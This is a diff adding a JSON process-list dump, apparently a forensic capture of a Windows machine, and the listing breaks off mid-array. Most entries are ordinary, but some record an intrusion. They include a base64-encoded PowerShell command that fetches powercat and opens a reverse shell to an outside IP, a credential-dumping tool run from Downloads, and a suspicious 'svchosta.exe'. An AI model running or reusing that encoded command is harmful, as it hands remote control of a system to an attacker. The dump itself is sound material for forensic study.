@@ -1,0 +1,909 @@
+
+[
+  {
+    "Args": null,
+    "PID": 4,
+    "Process": "System",
+    "__children": []
+  },
+  {
+    "Args": null,
+    "PID": 48,
+    "Process": "Secure System",
+    "__children": []
+  },
+  {
+    "Args": null,
+    "PID": 96,
+    "Process": "Registry",
+    "__children": []
+  },
+  {
+    "Args": "\\SystemRoot\\System32\\smss.exe",
+    "PID": 352,
+    "Process": "smss.exe",
+    "__children": []
+  },
+  {
+    "Args": "%SystemRoot%\\system32\\csrss.exe ObjectDirectory=\\Windows SharedSection=1024,20480,768 Windows=On SubSystemType=Windows ServerDll=basesrv,1 ServerDll=winsrv:UserServerDllInitialization,3 ServerDll=sxssrv,4 ProfileControl=Off MaxRequestThreads=16",
+    "PID": 436,
+    "Process": "csrss.exe",
+    "__children": []
+  },
+  {
+    "Args": "wininit.exe",
+    "PID": 512,
+    "Process": "wininit.exe",
+    "__children": []
+  },
+  {
+    "Args": "%SystemRoot%\\system32\\csrss.exe ObjectDirectory=\\Windows SharedSection=1024,20480,768 Windows=On SubSystemType=Windows ServerDll=basesrv,1 ServerDll=winsrv:UserServerDllInitialization,3 ServerDll=sxssrv,4 ProfileControl=Off MaxRequestThreads=16",
+    "PID": 528,
+    "Process": "csrss.exe",
+    "__children": []
+  },
+  {
+    "Args": "winlogon.exe",
+    "PID": 608,
+    "Process": "winlogon.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\services.exe",
+    "PID": 652,
+    "Process": "services.exe",
+    "__children": []
+  },
+  {
+    "Args": "\\??\\C:\\Windows\\system32\\lsaiso.exe",
+    "PID": 672,
+    "Process": "LsaIso.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\lsass.exe",
+    "PID": 680,
+    "Process": "lsass.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k DcomLaunch -p",
+    "PID": 792,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"fontdrvhost.exe\"",
+    "PID": 800,
+    "Process": "fontdrvhost.ex",
+    "__children": []
+  },
+  {
+    "Args": "\"fontdrvhost.exe\"",
+    "PID": 808,
+    "Process": "fontdrvhost.ex",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k RPCSS -p",
+    "PID": 912,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k DcomLaunch -p -s LSM",
+    "PID": 968,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"dwm.exe\"",
+    "PID": 1016,
+    "Process": "dwm.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalSystemNetworkRestricted -p -s HvHost",
+    "PID": 440,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": null,
+    "PID": 704,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k LocalSystemNetworkRestricted -p -s NcbService",
+    "PID": 932,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalServiceNetworkRestricted -p -s TimeBrokerSvc",
+    "PID": 1028,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k LocalServiceNetworkRestricted -p -s EventLog",
+    "PID": 1116,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalService -p -s nsi",
+    "PID": 1152,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalServiceNetworkRestricted -p -s Dhcp",
+    "PID": 1180,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k NetworkService -p -s NlaSvc",
+    "PID": 1284,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s ProfSvc",
+    "PID": 1356,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalService -p -s EventSystem",
+    "PID": 1364,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalSystemNetworkRestricted -p -s SysMain",
+    "PID": 1388,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k netsvcs -p -s Themes",
+    "PID": 1400,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s Schedule",
+    "PID": 1444,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s SENS",
+    "PID": 1536,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k LocalService -p -s netprofm",
+    "PID": 1544,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": null,
+    "PID": 1556,
+    "Process": "MemCompression",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalService -p",
+    "PID": 1604,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k LocalSystemNetworkRestricted -p -s AudioEndpointBuilder",
+    "PID": 1640,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalService -p -s FontCache",
+    "PID": 1648,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k LocalServiceNetworkRestricted -p",
+    "PID": 1776,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalServiceNetworkRestricted -p -s WinHttpAutoProxySvc",
+    "PID": 1860,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s UserManager",
+    "PID": 1868,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k NetSvcs -p -s hns",
+    "PID": 1928,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k NetworkService -p -s Dnscache",
+    "PID": 1964,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k LocalServiceNetworkRestricted -p",
+    "PID": 1972,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalServiceNetworkRestricted -p",
+    "PID": 1996,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k appmodel -p -s StateRepository",
+    "PID": 2044,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k netsvcs -p -s ShellHWDetection",
+    "PID": 1484,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k NetSvcs -s nvagent",
+    "PID": 2080,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\spoolsv.exe",
+    "PID": 2116,
+    "Process": "spoolsv.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalServiceNoNetworkFirewall -p",
+    "PID": 2176,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k NetworkService -p -s LanmanWorkstation",
+    "PID": 2232,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k netsvcs -p -s SharedAccess",
+    "PID": 2428,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalServiceNoNetwork -p",
+    "PID": 2468,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k NetworkService -p -s CryptSvc",
+    "PID": 2480,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k LocalServiceNoNetwork -p -s DPS",
+    "PID": 2492,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files\\Everything\\Everything.exe\" -svc",
+    "PID": 2504,
+    "Process": "Everything.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s Winmgmt",
+    "PID": 2520,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s LanmanServer",
+    "PID": 2620,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k LocalSystemNetworkRestricted -p -s TrkWks",
+    "PID": 2640,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files\\VMware\\VMware Tools\\VMware VGAuth\\VGAuthService.exe\"",
+    "PID": 2652,
+    "Process": "VGAuthService.",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files\\VMware\\VMware Tools\\vmtoolsd.exe\"",
+    "PID": 2660,
+    "Process": "vmtoolsd.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\vm3dservice.exe",
+    "PID": 2668,
+    "Process": "vm3dservice.ex",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s WpnService",
+    "PID": 2680,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k NetSvcs -p -s iphlpsvc",
+    "PID": 2772,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "vm3dservice.exe -n",
+    "PID": 2840,
+    "Process": "vm3dservice.ex",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k LocalService -p -s WdiServiceHost",
+    "PID": 2868,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\dllhost.exe /Processid:{02D4B3F1-FD88-11D1-960D-00805FC79235}",
+    "PID": 3092,
+    "Process": "dllhost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\wbem\\wmiprvse.exe",
+    "PID": 3216,
+    "Process": "WmiPrvSE.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\msdtc.exe",
+    "PID": 3384,
+    "Process": "msdtc.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalService -p -s DispBrokerDesktopSvc",
+    "PID": 3424,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k LocalServiceNetworkRestricted -s RmSvc",
+    "PID": 508,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "sihost.exe",
+    "PID": 2796,
+    "Process": "sihost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k UnistackSvcGroup -s CDPUserSvc",
+    "PID": 2328,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k UnistackSvcGroup -s WpnUserService",
+    "PID": 3788,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "taskhostw.exe {222A245B-E637-4AE9-A93F-A59CA119A75E}",
+    "PID": 4064,
+    "Process": "taskhostw.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k LocalSystemNetworkRestricted -p -s TabletInputService",
+    "PID": 4156,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s TokenBroker",
+    "PID": 4164,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"ctfmon.exe\"",
+    "PID": 4232,
+    "Process": "ctfmon.exe",
+    "__children": []
+  },
+  {
+    "Args": null,
+    "PID": 4332,
+    "Process": "userinit.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\Explorer.EXE",
+    "PID": 4376,
+    "Process": "explorer.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalService -p -s CDPSvc",
+    "PID": 4392,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k ClipboardSvcGroup -p -s cbdhsvc",
+    "PID": 4628,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\SearchIndexer.exe /Embedding",
+    "PID": 4776,
+    "Process": "SearchIndexer.",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Windows\\SystemApps\\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\\StartMenuExperienceHost.exe\" -ServerName:App.AppXywbrabmsek0gm3tkwpr5kwzbs55tkqay.mca",
+    "PID": 5060,
+    "Process": "StartMenuExper",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\RuntimeBroker.exe -Embedding",
+    "PID": 4428,
+    "Process": "RuntimeBroker.",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Windows\\SystemApps\\Microsoft.Windows.Search_cw5n1h2txyewy\\SearchApp.exe\" -ServerName:CortanaUI.AppX8z9r6jm96hw4bsbneegw0kyxx296wr9t.mca",
+    "PID": 4948,
+    "Process": "SearchApp.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\RuntimeBroker.exe -Embedding",
+    "PID": 5268,
+    "Process": "RuntimeBroker.",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\wbem\\wmiprvse.exe",
+    "PID": 5684,
+    "Process": "WmiPrvSE.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files\\VMware\\VMware Tools\\vmtoolsd.exe\" -n vmusr",
+    "PID": 5780,
+    "Process": "vmtoolsd.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalServiceAndNoImpersonation -p -s SSDPSRV",
+    "PID": 5884,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files\\Everything\\Everything.exe\" -startup",
+    "PID": 5964,
+    "Process": "Everything.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --no-startup-window --win-session-start /prefetch:5",
+    "PID": 6032,
+    "Process": "msedge.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --type=crashpad-handler \"--user-data-dir=C:\\Users\\mare\\AppData\\Local\\Microsoft\\Edge\\User Data\" /prefetch:7 --monitor-self-annotation=ptype=crashpad-handler \"--database=C:\\Users\\mare\\AppData\\Local\\Microsoft\\Edge\\User Data\\Crashpad\" --annotation=IsOfficialBuild=1 --annotation=channel= --annotation=chromium-version=111.0.5563.149 \"--annotation=exe=C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --annotation=plat=Win64 \"--annotation=prod=Microsoft Edge\" --annotation=ver=111.0.1661.62 --initial-client-data=0xf4,0xf8,0xfc,0xd0,0x108,0x7ffe4bfeb5f8,0x7ffe4bfeb608,0x7ffe4bfeb618",
+    "PID": 6104,
+    "Process": "msedge.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --type=gpu-process --gpu-preferences=UAAAAAAAAADgAAAYAAAAAAAAAAAAAAAAAABgAAAAAAAwAAAAAAAAAAAAAAAQAAAAAAAAAAAAAAAAAAAAAAAAABgAAAAAAAAAGAAAAAAAAAAIAAAAAAAAAAgAAAAAAAAACAAAAAAAAAA= --mojo-platform-channel-handle=1952 --field-trial-handle=2188,i,5072571714917754935,11449083068463613233,131072 /prefetch:2",
+    "PID": 2712,
+    "Process": "msedge.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --type=utility --utility-sub-type=network.mojom.NetworkService --lang=en-US --service-sandbox-type=none --mojo-platform-channel-handle=2064 --field-trial-handle=2188,i,5072571714917754935,11449083068463613233,131072 /prefetch:3",
+    "PID": 3992,
+    "Process": "msedge.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --type=utility --utility-sub-type=storage.mojom.StorageService --lang=en-US --service-sandbox-type=service --mojo-platform-channel-handle=2460 --field-trial-handle=2188,i,5072571714917754935,11449083068463613233,131072 /prefetch:8",
+    "PID": 3860,
+    "Process": "msedge.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s Appinfo",
+    "PID": 6240,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --type=renderer --instant-process --first-renderer-process --lang=en-US --js-flags=--ms-user-locale=en_MY --device-scale-factor=1.25 --num-raster-threads=1 --renderer-client-id=11 --time-ticks-at-unix-epoch=-1680395377032507 --launch-time-ticks=35470881 --mojo-platform-channel-handle=4532 --field-trial-handle=2188,i,5072571714917754935,11449083068463613233,131072 /prefetch:1",
+    "PID": 6496,
+    "Process": "msedge.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --type=renderer --lang=en-US --js-flags=--ms-user-locale=en_MY --device-scale-factor=1.25 --num-raster-threads=1 --renderer-client-id=12 --time-ticks-at-unix-epoch=-1680395377032507 --launch-time-ticks=35617659 --mojo-platform-channel-handle=5264 --field-trial-handle=2188,i,5072571714917754935,11449083068463613233,131072 /prefetch:1",
+    "PID": 6600,
+    "Process": "msedge.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s lfsvc",
+    "PID": 6664,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\SgrmBroker.exe",
+    "PID": 6384,
+    "Process": "SgrmBroker.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k LocalSystemNetworkRestricted -p -s StorSvc",
+    "PID": 6900,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s UsoSvc",
+    "PID": 5036,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k LocalServiceNetworkRestricted -p -s wscsvc",
+    "PID": 6112,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k UnistackSvcGroup",
+    "PID": 7036,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": null,
+    "PID": 7148,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\SecurityHealthService.exe",
+    "PID": 5236,
+    "Process": "SecurityHealth",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k LocalSystemNetworkRestricted -p -s WdiSystemHost",
+    "PID": 6316,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "taskhostw.exe",
+    "PID": 3540,
+    "Process": "taskhostw.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k LocalServiceNetworkRestricted -p -s lmhosts",
+    "PID": 5432,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s wlidsvc",
+    "PID": 6204,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k netsvcs -p",
+    "PID": 5392,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k LocalService -p -s LicenseManager",
+    "PID": 1056,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s wuauserv",
+    "PID": 2068,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k wsappx -p -s AppXSvc",
+    "PID": 5240,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalService -p -s fdPHost",
+    "PID": 5116,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k LocalServiceNoNetwork -p -s NcdAutoSetup",
+    "PID": 4664,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalServiceAndNoImpersonation -p -s FDResPub",
+    "PID": 2944,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s gpsvc",
+    "PID": 2364,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalSystemNetworkRestricted -p -s DeviceAssociationService",
+    "PID": 6476,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "dashost.exe {33236c0f-0a13-4a91-b11d4740346a1e85}",
+    "PID": 4548,
+    "Process": "dasHost.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Windows\\system32\\SearchProtocolHost.exe\" Global\\UsGthrFltPipeMssGthrPipe1_ Global\\UsGthrCtrlFltPipeMssGthrPipe1 1 -2147483646 \"Software\\Microsoft\\Windows Search\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT; MS Search 4.0 Robot)\" \"C:\\ProgramData\\Microsoft\\Search\\Data\\Temp\\usgthrsvc\" \"DownLevelDaemon\" ",
+    "PID": 336,
+    "Process": "SearchProtocol",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k appmodel -p -s camsvc",
+    "PID": 3140,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Windows\\SystemApps\\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\\InputApp\\TextInputHost.exe\" -ServerName:InputApp.AppX9jnwykgrccxc8by3hsrsh07r423xzvav.mca",
+    "PID": 5640,
+    "Process": "TextInputHost.",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\DllHost.exe /Processid:{973D20D7-562D-44B9-B70B-5A0F49CCDF3F}",
+    "PID": 1256,
+    "Process": "dllhost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\smartscreen.exe -Embedding",
+    "PID": 3404,
+    "Process": "smartscreen.ex",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Windows\\system32\\notepad.exe\" ",
+    "PID": 1788,
+    "Process": "notepad.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Windows\\System32\\cmd.exe\" ",
+    "PID": 4340,
+    "Process": "cmd.exe",
+    "__children": []
+  },
+  {
+    "Args": "\\??\\C:\\Windows\\system32\\conhost.exe 0x4",
+    "PID": 2444,
+    "Process": "conhost.exe",
+    "__children": []
+  },
+  {
+    "Args": "cmd",
+    "PID": 5620,
+    "Process": "cmd.exe",
+    "__children": []
+  },
+  {
+    "Args": "\\??\\C:\\Windows\\system32\\conhost.exe 0x4",
+    "PID": 3560,
+    "Process": "conhost.exe",
+    "__children": []
+  },
+  {
+    "Args": "svchosta.exe",
+    "PID": 1044,
+    "Process": "svchosta.exe",
+    "__children": []
+  },
+  {
+    "Args": "cmd",
+    "PID": 6816,
+    "Process": "cmd.exe",
+    "__children": []
+  },
+  {
+    "Args": "\\??\\C:\\Windows\\system32\\conhost.exe 0x4",
+    "PID": 6692,
+    "Process": "conhost.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files (x86)\\Microsoft Office\\Office12\\WINWORD.EXE\" /n /dde",
+    "PID": 3156,
+    "Process": "WINWORD.EXE",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalSystemNetworkRestricted -p -s PcaSvc",
+    "PID": 3548,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\splwow64.exe 8192",
+    "PID": 1704,
+    "Process": "splwow64.exe",
+    "__children": []
+  },
+  {
+    "Args": "cmd /c powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAHkAcwB0AGUAbQAuAE4AZQB0AC4AVwBlAGIAYwBsAGkAZQBuAHQAKQAuAEQAbwB3AG4AbABvAGEAZABTAHQAcgBpAG4AZwAoACcAaAB0AHQAcABzADoALwAvAHIAYQB3AC4AZwBpAHQAaAB1AGIAdQBzAGUAcgBjAG8AbgB0AGUAbgB0AC4AYwBvAG0ALwBiAGUAcwBpAG0AbwByAGgAaQBuAG8ALwBwAG8AdwBlAHIAYwBhAHQALwBtAGEAcwB0AGUAcgAvAHAAbwB3AGUAcgBjAGEAdAAuAHAAcwAxACcAKQA7ACAAcABvAHcAZQByAGMAYQB0ACAALQBjACAAMQAzADkALgA1ADkALgAxADIAMwAuADUANwAgAC0AcAAgADkAMAA5ADAAIAAtAGUAIABjAG0AZAA=",
+    "PID": 4108,
+    "Process": "cmd.exe",
+    "__children": []
+  },
+  {
+    "Args": "\\??\\C:\\Windows\\system32\\conhost.exe 0x4",
+    "PID": 6420,
+    "Process": "conhost.exe",
+    "__children": []
+  },
+  {
+    "Args": "powershell  -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAHkAcwB0AGUAbQAuAE4AZQB0AC4AVwBlAGIAYwBsAGkAZQBuAHQAKQAuAEQAbwB3AG4AbABvAGEAZABTAHQAcgBpAG4AZwAoACcAaAB0AHQAcABzADoALwAvAHIAYQB3AC4AZwBpAHQAaAB1AGIAdQBzAGUAcgBjAG8AbgB0AGUAbgB0AC4AYwBvAG0ALwBiAGUAcwBpAG0AbwByAGgAaQBuAG8ALwBwAG8AdwBlAHIAYwBhAHQALwBtAGEAcwB0AGUAcgAvAHAAbwB3AGUAcgBjAGEAdAAuAHAAcwAxACcAKQA7ACAAcABvAHcAZQByAGMAYQB0ACAALQBjACAAMQAzADkALgA1ADkALgAxADIAMwAuADUANwAgAC0AcAAgADkAMAA5ADAAIAAtAGUAIABjAG0AZAA=",
+    "PID": 5700,
+    "Process": "powershell.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"cmd\"",
+    "PID": 6220,
+    "Process": "cmd.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k PrintWorkflow -s PrintWorkflowUserSvc",
+    "PID": 5764,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\AUDIODG.EXE 0x144",
+    "PID": 1236,
+    "Process": "audiodg.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Users\\mare\\Downloads\\RamCapture64.exe\" ",
+    "PID": 960,
+    "Process": "RamCapture64.e",
+    "__children": []
+  },
+  {
+    "Args": "\\??\\C:\\Windows\\system32\\conhost.exe 0x4",
+    "PID": 5812,
+    "Process": "conhost.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files (x86)\\Google\\Update\\GoogleUpdate.exe\" /ua /installsource scheduler",
+    "PID": 5852,
+    "Process": "GoogleUpdate.e",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files (x86)\\Google\\Update\\GoogleUpdate.exe\" /c",
+    "PID": 5192,
+    "Process": "GoogleUpdate.e",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\System32\\svchost.exe -k netsvcs -p -s BITS",
+    "PID": 5680,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Users\\mare\\Downloads\\x64\\mimikatz.exe\" ",
+    "PID": 1760,
+    "Process": "mimikatz.exe",
+    "__children": []
+  },
+  {
+    "Args": "\\??\\C:\\Windows\\system32\\conhost.exe 0x4",
+    "PID": 2828,
+    "Process": "conhost.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Windows\\system32\\SearchFilterHost.exe\" 0 804 812 820 8192 816 800 ",
+    "PID": 6800,
+    "Process": "SearchFilterHo",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files (x86)\\Microsoft\\EdgeUpdate\\MicrosoftEdgeUpdate.exe\" /ua /installsource scheduler",
+    "PID": 5096,
+    "Process": "MicrosoftEdgeU",
+    "__children": []
